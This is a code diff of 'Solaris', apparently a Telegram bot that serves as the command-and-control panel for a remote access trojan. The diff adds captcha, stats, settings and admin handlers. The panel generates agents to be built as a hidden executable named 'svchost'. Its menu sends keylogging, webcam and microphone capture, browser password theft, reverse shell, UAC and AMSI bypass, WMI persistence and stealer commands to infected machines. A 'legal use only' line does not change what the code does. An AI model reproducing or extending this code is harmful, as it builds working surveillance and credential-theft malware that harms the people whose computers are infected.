@@ -58,36 +58,38 @@ async def _o(i):
         db.row_factory = aiosqlite.Row; cur = await db.execute("SELECT * FROM operators WHERE user_id=? AND active=1", (i,)); r = await cur.fetchone()
         return dict(r) if r else None
 
+# ─── ГЛАВНОЕ МЕНЮ ────────────────────────────────────────────────────────
 async def _m(a=False):
     kb = InlineKeyboardBuilder()
-    kb.button(text="🖥 Панель", callback_data="menu:connect")
-    kb.button(text="📋 Список", callback_data="menu:agents")
-    kb.button(text="📊 Статистика", callback_data="menu:stats")
-    kb.button(text="⚙️ Настройки", callback_data="menu:settings")
-    kb.button(text="🛠 Утилиты", callback_data="menu:utils")
-    kb.button(text="📖 Инфо", callback_data="menu:info")
-    if a: kb.button(text="👑 Админка", callback_data="admin:main")
+    kb.button(text="Панель", callback_data="menu:connect")
+    kb.button(text="Список", callback_data="menu:agents")
+    kb.button(text="Статистика", callback_data="menu:stats")
+    kb.button(text="Настройки", callback_data="menu:settings")
+    kb.button(text="Утилиты", callback_data="menu:utils")
+    kb.button(text="Инфо", callback_data="menu:info")
+    if a: kb.button(text="Админка", callback_data="admin:main")
     kb.adjust(2, 2, 2, 1 if a else 2)
     return kb.as_markup()
 
 async def _ac(k):
     kb = InlineKeyboardBuilder()
     r = [
-        ("📸 Скрин", "screenshot"), ("🎥 Запись", "screenrec"), ("⌨️ Кейлог", "keylogger"),
-        ("📂 Файлы", "files"), ("💻 Шелл", "shell"), ("📝 Буфер", "clipboard"),
-        ("📷 Вебка", "webcam"), ("🎤 Мик", "mic"), ("🪟 Проц", "processes"),
-        ("📶 Wi-Fi", "wifi"), ("🔑 Пароли", "browsers"), ("🌐 Гео", "ipgeo"),
-        ("🖱 Мышь", "input"), ("🔊 Звук", "volume"), ("🔒 Блок", "lock"),
-        ("🔌 Питание", "power"), ("❌ Закрыть", "quit"), ("🗑 Удал", "uninstall"),
-        ("💬 Msg", "msgbox"), ("📁 Авто", "autostart"), ("🔄 Обн", "update"),
-        ("🛡 UAC", "uac"), ("🧠 AMSI", "amsi"), ("💀 Rev", "revshell"),
-        ("👻 Mem", "memexec"), ("🔗 WMI", "persist_wmi"), ("🕵️ Steal", "stealer_adv")
+        ("Скрин", "screenshot"), ("Запись", "screenrec"), ("Кейлог", "keylogger"),
+        ("Файлы", "files"), ("Шелл", "shell"), ("Буфер", "clipboard"),
+        ("Вебка", "webcam"), ("Мик", "mic"), ("Проц", "processes"),
+        ("Wi-Fi", "wifi"), ("Пароли", "browsers"), ("Гео", "ipgeo"),
+        ("Мышь", "input"), ("Звук", "volume"), ("Блок", "lock"),
+        ("Питание", "power"), ("Закрыть", "quit"), ("Удал", "uninstall"),
+        ("Msg", "msgbox"), ("Авто", "autostart"), ("Обн", "update"),
+        ("UAC", "uac"), ("AMSI", "amsi"), ("Rev", "revshell"),
+        ("Mem", "memexec"), ("WMI", "persist_wmi"), ("Steal", "stealer_adv")
     ]
     for t, c in r: kb.button(text=t, callback_data=f"cmd:{c}:{k}")
-    kb.button(text="⬅️ Назад", callback_data="menu:agents")
+    kb.button(text="Назад", callback_data="menu:agents")
     kb.adjust(2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 2, 1)
     return kb.as_markup()
 
+# ─── КАПЧА ───────────────────────────────────────────────────────────────
 @dp.message(CommandStart())
 async def _start(m: Message):
     a = m.text.split(maxsplit=1)
@@ -110,14 +112,14 @@ async def _start(m: Message):
 
     captcha_state[m.from_user.id] = {"step": 1}
     kb = InlineKeyboardBuilder()
-    kb.button(text="🍎", callback_data="cap:1:bad")
-    kb.button(text="🍌", callback_data="cap:1:bad")
-    kb.button(text="🍇", callback_data="cap:1:good")
-    kb.button(text="🍓", callback_data="cap:1:bad")
+    kb.button(text="Яблоко", callback_data="cap:1:bad")
+    kb.button(text="Банан", callback_data="cap:1:bad")
+    kb.button(text="Виноград", callback_data="cap:1:good")
+    kb.button(text="Клубника", callback_data="cap:1:bad")
     kb.adjust(2, 2)
     
     await m.answer(
-        "🔐 <b>Шаг 1/3: Выбери 🍇 (виноград)</b>\n\n"
+        "Шаг 1/3: Выбери Виноград\n\n"
         "Для доступа к панели подтверди, что ты человек:",
         reply_markup=kb.as_markup()
     )
@@ -135,7 +137,7 @@ async def _cap(c: CallbackQuery):
 
     if ans == "bad":
         del captcha_state[uid]
-        await c.message.edit_text("❌ Неверно. Капча провалена. Попробуй /start заново.")
+        await c.message.edit_text("Неверно. Капча провалена. Попробуй /start заново.")
         return
 
     if step == 1:
@@ -152,8 +154,8 @@ async def _cap(c: CallbackQuery):
         kb.adjust(2, 2)
         
         await c.message.edit_text(
-            f"🔐 <b>Шаг 2/3: Реши пример</b>\n\n"
-            f"Сколько будет <code>{a} + {b}</code>?",
+            f"Шаг 2/3: Реши пример\n\n"
+            f"Сколько будет {a} + {b}?",
             reply_markup=kb.as_markup()
         )
         await c.answer()
@@ -161,7 +163,7 @@ async def _cap(c: CallbackQuery):
     elif step == 2:
         if ans != captcha_state[uid]["ans"]:
             del captcha_state[uid]
-            await c.message.edit_text("❌ Неверный ответ. Попробуй /start заново.")
+            await c.message.edit_text("Неверный ответ. Попробуй /start заново.")
             return
             
         captcha_state[uid]["step"] = 3
@@ -180,8 +182,8 @@ async def _cap(c: CallbackQuery):
         kb.adjust(3, 3)
         
         await c.message.edit_text(
-            f"🔐 <b>Шаг 3/3: Найди число</b>\n\n"
-            f"Нажми на <b>{target}</b>:",
+            f"Шаг 3/3: Найди число\n\n"
+            f"Нажми на {target}:",
             reply_markup=kb.as_markup()
         )
         await c.answer()
@@ -189,7 +191,7 @@ async def _cap(c: CallbackQuery):
     elif step == 3:
         if ans != captcha_state[uid]["ans"]:
             del captcha_state[uid]
-            await c.message.edit_text("❌ Неверно. Попробуй /start заново.")
+            await c.message.edit_text("Неверно. Попробуй /start заново.")
             return
             
         del captcha_state[uid]
@@ -200,19 +202,18 @@ async def _cap(c: CallbackQuery):
         await c.message.delete()
         await _send_welcome(c.message, is_callback=True)
 
+# ─── ПРИВЕТСТВИЕ ─────────────────────────────────────────────────────────
 async def _send_welcome(msg: Message, is_callback=False):
     op = await _o(msg.chat.id)
     if not op: return
     
     text = (
-        "┏━━━━━━━━━━━━━━━━━━━━━━━━┓\n"
-        "      <b>Solaris</b>\n"
-        "┗━━━━━━━━━━━━━━━━━━━━━━━━┛\n\n"
+        "Solaris\n\n"
         "Добро пожаловать в панель управления.\n"
-        "Твой статус: <b>Оператор</b>\n\n"
-        "👤 <b>Owner:</b> <a href='tg://user?id=123456789'>@Adruan</a>\n"
-        "📢 <b>News:</b> <a href='https://t.me/+jCkWmHkRd-kwYThi'>Канал</a>\n\n"
-        "<i>Выбери действие ниже:</i>"
+        "Твой статус: Оператор\n\n"
+        "Owner: @Adruan\n"
+        "News: Канал\n\n"
+        "Выбери действие ниже:"
     )
     
     if is_callback:
@@ -225,15 +226,14 @@ async def _cmm(c: CallbackQuery):
     op = await _o(c.from_user.id)
     if op:
         text = (
-            "┏━━━━━━━━━━━━━━━━━━━━━━━━┓\n"
-            "      <b>Solaris</b>\n"
-            "┗━━━━━━━━━━━━━━━━━━━━━━━━┛\n\n"
-            "👤 <b>Owner:</b> <a href='tg://user?id=123456789'>@Adruan</a>\n"
-            "📢 <b>News:</b> <a href='https://t.me/+jCkWmHkRd-kwYThi'>Канал</a>"
+            "Solaris\n\n"
+            "Owner: @Adruan\n"
+            "News: Канал"
         )
         await c.message.edit_text(text, reply_markup=await _m(op["role"] == "admin"), disable_web_page_preview=True)
     await c.answer()
 
+# ─── ПАНЕЛЬ (ГЕНЕРАЦИЯ) ──────────────────────────────────────────────────
 @dp.callback_query(F.data == "menu:connect")
 async def _c_connect(c: CallbackQuery):
     op = await _o(c.from_user.id)
@@ -246,7 +246,7 @@ async def _c_connect(c: CallbackQuery):
     
     agent_path = Path(__file__).parent / "agent_template.py"
     if not agent_path.exists():
-        await c.message.edit_text("❌ Ошибка: файл agent_template.py не найден на сервере.")
+        await c.message.edit_text("Ошибка: файл agent_template.py не найден на сервере.")
         return
 
     source = agent_path.read_text(encoding="utf-8")
@@ -261,21 +261,22 @@ async def _c_connect(c: CallbackQuery):
 
     await c.message.answer_document(
         FSInputFile(file_path, filename=file_path.name),
-        caption=f"📄 <b>Агент сгенерирован</b>\n\n"
+        caption=f"Агент сгенерирован\n\n"
                 f"Ключ: <code>{agent_key}</code>\n"
                 f"Собери на Windows:\n"
                 f"<code>pyinstaller --onefile --noconsole --name svchost {file_path.name}</code>"
     )
 
+# ─── УТИЛИТЫ ─────────────────────────────────────────────────────────────
 @dp.callback_query(F.data == "menu:utils")
 async def _utils(c: CallbackQuery):
     kb = InlineKeyboardBuilder()
-    kb.button(text="🔗 Сократить ссылку", callback_data="util:short")
-    kb.button(text="🆔 Мой ID", callback_data="util:myid")
-    kb.button(text="📡 Пинг бота", callback_data="util:ping")
-    kb.button(text="⬅️ Назад", callback_data="menu:main")
+    kb.button(text="Сократить ссылку", callback_data="util:short")
+    kb.button(text="Мой ID", callback_data="util:myid")
+    kb.button(text="Пинг бота", callback_data="util:ping")
+    kb.button(text="Назад", callback_data="menu:main")
     kb.adjust(1)
-    await c.message.edit_text("🛠 <b>Утилиты</b>\n\nДополнительный функционал:", reply_markup=kb.as_markup())
+    await c.message.edit_text("Утилиты\n\nДополнительный функционал:", reply_markup=kb.as_markup())
     await c.answer()
 
 @dp.callback_query(F.data == "util:myid")
@@ -287,19 +288,104 @@ async def _util_ping(c: CallbackQuery):
     start = time.time()
     await c.answer("Понг!")
     end = time.time()
-    await c.message.answer(f"🏓 Пинг: {int((end - start) * 1000)}ms")
+    await c.message.answer(f"Пинг: {int((end - start) * 1000)}ms")
 
+@dp.callback_query(F.data == "util:short")
+async def _util_short(c: CallbackQuery):
+    await c.message.edit_text("Отправь ссылку в чат, я её сокращу.", reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="menu:utils")]]))
+    await c.answer()
+
+# ─── ИНФО ────────────────────────────────────────────────────────────────
 @dp.callback_query(F.data == "menu:info")
 async def _info(c: CallbackQuery):
     text = (
-        "📖 <b>Информация</b>\n\n"
+        "Информация\n\n"
         "Данный бот предназначен для удаленного администрирования.\n"
         "Связь с разработчиком: @Adruan\n\n"
-        "⚠️ <i>Используй только в легальных целях.</i>"
+        "Используй только в легальных целях."
     )
-    await c.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="⬅️ Назад", callback_data="menu:main")]]))
+    await c.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="menu:main")]]))
     await c.answer()
 
+# ─── СТАТИСТИКА ──────────────────────────────────────────────────────────
+@dp.callback_query(F.data == "menu:stats")
+async def _stats(c: CallbackQuery):
+    async with aiosqlite.connect(DB) as db:
+        cur = await db.execute("SELECT COUNT(*) FROM agents"); a = (await cur.fetchone())[0]
+        cur = await db.execute("SELECT COUNT(*) FROM operators"); o = (await cur.fetchone())[0]
+        cur = await db.execute("SELECT COUNT(*) FROM commands"); cm = (await cur.fetchone())[0]
+    
+    uptime = int(time.time() - float(await _g("panel_started_at", "0")))
+    h, rem = divmod(uptime, 3600); m, s = divmod(rem, 60)
+    
+    text = (
+        "Статистика\n\n"
+        f"Агентов: {a}\n"
+        f"Операторов: {o}\n"
+        f"Команд выполнено: {cm}\n\n"
+        f"Аптайм панели: {h}ч {m}м {s}с"
+    )
+    await c.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="menu:main")]]))
+    await c.answer()
+
+# ─── НАСТРОЙКИ ───────────────────────────────────────────────────────────
+@dp.callback_query(F.data == "menu:settings")
+async def _settings(c: CallbackQuery):
+    interval = await _g("ping_interval", "30")
+    retention = await _g("log_retention_days", "7")
+    text = (
+        "Настройки\n\n"
+        f"Интервал пинга: {interval} сек\n"
+        f"Хранение логов: {retention} дней\n\n"
+        "Для изменения используй:\n"
+        "<code>/setval ping_interval 60</code>"
+    )
+    await c.message.edit_text(text, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="menu:main")]]))
+    await c.answer()
+
+@dp.message(Command("setval"))
+async def _setval(m: Message):
+    op = await _o(m.from_user.id)
+    if not op or op["role"] != "admin":
+        return
+    p = m.text.split(maxsplit=2)
+    if len(p) < 3: return
+    async with aiosqlite.connect(DB) as db:
+        await db.execute("INSERT OR REPLACE INTO settings(key, value) VALUES(?, ?)", (p[1], p[2]))
+        await db.commit()
+    await m.answer("Сохранено.")
+
+# ─── АДМИНКА ─────────────────────────────────────────────────────────────
+@dp.callback_query(F.data == "admin:main")
+async def _admin(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op or op["role"] != "admin":
+        await c.answer("Нет доступа", show_alert=True); return
+    
+    kb = InlineKeyboardBuilder()
+    kb.button(text="Список операторов", callback_data="admin:ops")
+    kb.button(text="Назад", callback_data="menu:main")
+    await c.message.edit_text("Админка", reply_markup=kb.as_markup())
+    await c.answer()
+
+@dp.callback_query(F.data == "admin:ops")
+async def _admin_ops(c: CallbackQuery):
+    op = await _o(c.from_user.id)
+    if not op or op["role"] != "admin": return
+    
+    async with aiosqlite.connect(DB) as db:
+        db.row_factory = aiosqlite.Row
+        cur = await db.execute("SELECT * FROM operators")
+        rows = await cur.fetchall()
+    
+    t = "Операторы:\n\n"
+    for r in rows:
+        t += f"ID: {r['user_id']} | @{r['username']} | {r['role']}\n"
+        
+    await c.message.edit_text(t, reply_markup=InlineKeyboardMarkup(inline_keyboard=[[InlineKeyboardButton(text="Назад", callback_data="admin:main")]]))
+    await c.answer()
+
+# ─── АГЕНТЫ И КОМАНДЫ (ОСНОВА) ───────────────────────────────────────────
 @dp.callback_query(F.data == "menu:agents")
 async def _ca(c: CallbackQuery):
     op = await _o(c.from_user.id)
@@ -309,12 +395,12 @@ async def _ca(c: CallbackQuery):
         cur = await db.execute("SELECT * FROM agents ORDER BY last_seen DESC") if op["role"] == "admin" else await db.execute("SELECT * FROM agents WHERE operator_id=? ORDER BY last_seen DESC", (c.from_user.id,))
         ag = [dict(r) for r in await cur.fetchall()]
     kb = InlineKeyboardBuilder()
-    l = ["📋 <b>Список агентов</b>", ""]
+    l = ["Список агентов\n"]
     for i, a in enumerate(ag, 1):
-        st = "🟢" if (time.time() - a["last_seen"]) < 90 else "🔴"
-        l.append(f"{i}. {st} <b>{a['hostname']}</b> — {a['os']}")
-        kb.button(text=f"{i}. {a['hostname']} {st}", callback_data=f"agent:{a['agent_key']}")
-    kb.button(text="⬅️ Назад", callback_data="menu:main"); kb.adjust(1)
+        st = "Online" if (time.time() - a["last_seen"]) < 90 else "Offline"
+        l.append(f"{i}. {st} | {a['hostname']} - {a['os']}")
+        kb.button(text=f"{i}. {a['hostname']}", callback_data=f"agent:{a['agent_key']}")
+    kb.button(text="Назад", callback_data="menu:main"); kb.adjust(1)
     await c.message.edit_text("\n".join(l) if ag else "Пусто.", reply_markup=kb.as_markup())
     await c.answer()
 
@@ -326,7 +412,7 @@ async def _cag(c: CallbackQuery):
     async with aiosqlite.connect(DB) as db:
         db.row_factory = aiosqlite.Row; cur = await db.execute("SELECT * FROM agents WHERE agent_key=?", (k,)); a = await cur.fetchone()
     if not a: await c.answer("Not found"); return
-    await c.message.edit_text(f"🖥 <b>{a['hostname']}</b>\nKey: <code>{k}</code>\nOS: {a['os']}\nIP: {a['ip']}", reply_markup=await _ac(k))
+    await c.message.edit_text(f"{a['hostname']}\nKey: <code>{k}</code>\nOS: {a['os']}\nIP: {a['ip']}", reply_markup=await _ac(k))
     await c.answer()
 
 @dp.callback_query(F.data.startswith("cmd:"))
@@ -351,7 +437,7 @@ async def _cs(m: Message):
     async with aiosqlite.connect(DB) as db:
         cur = await db.execute("INSERT INTO commands(agent_key, type, payload, status, created_at) VALUES(?, ?, ?, 'new', ?)", (k, t, en, time.time()))
         cid = cur.lastrowid; await db.commit()
-    await m.answer(f"✅ #{cid} queued for {k[:8]}")
+    await m.answer(f"#{cid} queued for {k[:8]}")
 
 @dp.message(F.text.startswith("[PING]"))
 async def _cp(m: Message):
@@ -384,7 +470,7 @@ async def _cr(m: Message):
         await db.execute("UPDATE commands SET status=?, result=?, updated_at=? WHERE id=?", (st, rs, time.time(), cid))
         cur = await db.execute("SELECT a.operator_id FROM agents a JOIN commands c ON c.agent_key=a.agent_key WHERE c.id=?", (cid,))
         r = await cur.fetchone(); await db.commit()
-    if r and bot: await bot.send_message(r[0], f"📨 #{cid} ({st}):\n<pre>{rs[:3500]}</pre>")
+    if r and bot: await bot.send_message(r[0], f"#{cid} ({st}):\n<pre>{rs[:3500]}</pre>")
 
 @dp.message(F.photo | F.document | F.audio | F.voice | F.video)
 async def _cf(m: Message):
